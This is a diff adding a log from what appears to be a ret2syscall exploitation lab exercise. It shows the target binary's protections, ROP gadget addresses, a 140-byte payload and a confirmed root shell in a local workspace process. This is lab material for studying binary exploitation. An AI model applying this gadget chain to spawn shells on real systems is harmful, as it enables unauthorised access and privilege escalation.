@@ -1,0 +1,20 @@
+
+==============================================================================
+  03_ret2syscall/ret2syscall
+==============================================================================
+RELRO:      Partial RELRO
+Stack:      No canary found
+NX:         NX enabled
+PIE:        No PIE (0x8048000)
+Stripped:   No
+Debuginfo:  Yes
+[*] pop eax ; ret               : 0x80bb196
+[*] pop edx ; pop ecx ; pop ebx : 0x806eb90
+[*] int 0x80                    : 0x8049421
+[*] '/bin/sh'                   : 0x80be408
+[*] payload (140 bytes)
+[x] Starting local process '/workspace/03_ret2syscall/ret2syscall'
+[+] Starting local process '/workspace/03_ret2syscall/ret2syscall': pid 9
+[+] [ret2syscall] shell confirmed: PWNED::ret2syscall
+    uid=0(root) gid=0(root) groups=0(root)
+[*] Stopped process '/workspace/03_ret2syscall/ret2syscall' (pid 9)
